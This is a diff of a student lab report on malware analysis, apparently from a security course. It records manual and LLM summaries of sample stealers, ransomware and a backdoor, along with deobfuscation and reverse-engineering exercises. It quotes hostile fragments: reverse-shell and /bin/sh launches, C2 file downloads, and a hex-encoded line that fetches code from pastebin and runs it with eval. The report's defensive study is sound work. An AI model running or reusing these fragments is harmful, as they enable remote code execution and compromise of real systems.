@@ -13,6 +13,7 @@
 ### 3. Code summarization
 
 `src/p0.py`
+
 From visual inspection, the two main operations are:
 
 - writes env vars to file named `.env`
@@ -23,6 +24,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc3.png)
 
 `src/p1.py`
+
 From visual inspection, it uses an entry in the Window's Registry to maintain persistence and steal information
 
 LLM Summarization:
@@ -30,6 +32,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc4.png)
 
 `src/p2.py`
+
 From visual inspection, the purpose of this code is to make a locked in fullscreen lock for ransomware.
 
 LLM Summarization:
@@ -39,6 +42,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc5-2.png)
 
 `src/p3.py`
+
 From visual inspection, the program responds to the `sysinfo` command.
 
 LLM Summarization:
@@ -46,6 +50,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc6.png)
 
 `src/p4.py`
+
 From visual inspection, the types of data the program accesses are the ALLOWED filetypes (pdf, jpeg, png, etc)
 
 And the mechanism for exfiltration is the `send_discord_message` function.
@@ -55,6 +60,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc7.png)
 
 `src/p5.py`
+
 From visual inspection, the program acesses all Steam session files and the config directory. 
 
 And the mechanism for exfiltration is done via an HTTP POST request to a previously retrieved URL.
@@ -64,6 +70,7 @@ LLM Summarization:
 ![](../assets/screenshots/labs8/8-1/doc8.png)
 
 `src/p6.py`
+
 From visual inspection, the function of this program is to act as a backdoor to compromise a system. It can execute the following types of payloads:
 
 - File Downloads
@@ -136,3 +143,83 @@ LLM Summarization:
 | file_creation | with open(file_path, "wb") as f: f.write(r.get(URL+"download/"+task_name, verify=False).content); with open("/tmp/data.bak", "wb") as f: f.write(module_content) |
 | process_launching | multiprocessing.Process(target=reverse_shell, args=(task["args"]["address"], task["args"]["port"])).start(); sp.call(["/bin/sh", "-i"]); sp.Popen(["python3", "/tmp/save_dat01"]) |
 | env_variable_access | os.getuid() == 0; socket.gethostbyname(socket.gethostname()); sp.getoutput("whoami") |
+
+### 7. Repository analysis via git
+
+**File Analysis**
+
+![](../assets/screenshots/labs8/8-7/repo1.png)
+
+**Commit Analysis**
+
+![](../assets/screenshots/labs8/8-7/repo2.png)
+
+**Pull Request Analysis**
+
+![](../assets/screenshots/labs8/8-7/repo3.png)
+
+### 11. Python deobfuscation
+
+![](../assets/screenshots/labs8/8-7/deob1.png)
+
+![](../assets/screenshots/labs8/8-7/deob2.png)
+
+![](../assets/screenshots/labs8/8-7/deob3.png)
+
+![](../assets/screenshots/labs8/8-7/deob4.png)
+
+![](../assets/screenshots/labs8/8-7/deob5.png)
+
+**Manual Run of:**
+
+```python
+import requests
+eval(requests.get('\x68\x74\x74\x70\x73\x3a\x2f\x2f\x70\x61\x73\x74\x65\x62\x69\x6e\x2e\x63\x6f\x6d\x2f\x72\x61\x77\x2f\x66\x38\x34\x64\x66\x77\x30\x6d').text)
+```
+
+![](../assets/screenshots/labs8/8-7/deob6.png)
+
+**LLM Determination:**
+
+![](../assets/screenshots/labs8/8-7/deob7.png)
+
+**Correct?:** Yes, the manual execution shows this, is essentially correct. The `pastebin` URL returns `print("code from pastebin.com")` which is executed as the LLM states. The only thing it could have further done was check what the URL returns to give even more detail on the code tht would be executed.
+
+**Social Engineering Version**
+
+![](../assets/screenshots/labs8/8-7/deob8.png)
+
+As can be seen, the social engineering did not really work as the LLM still gave he same answer (for the most part). So no, it did not change it's assesment.
+
+**`bloat.py` Level**
+
+![](../assets/screenshots/labs8/8-7/deob9.png)
+
+![](../assets/screenshots/labs8/8-7/deob10.png)
+
+![](../assets/screenshots/labs8/8-7/deob11.png)
+
+### 14. Binary reverse-engineering
+
+![](../assets/screenshots/labs8/8-8/re1.png)
+
+![](../assets/screenshots/labs8/8-8/re2.png)
+
+### 16. Binary reverse engineering with Ghidra
+
+![](../assets/screenshots/labs8/8-8/re3.png)
+
+![](../assets/screenshots/labs8/8-8/re4.png)
+
+### 18. Binary analysis with radare2
+
+![](../assets/screenshots/labs8/8-8/re5.png)
+
+![](../assets/screenshots/labs8/8-8/re6.png)
+
+
+
+
+
+
+
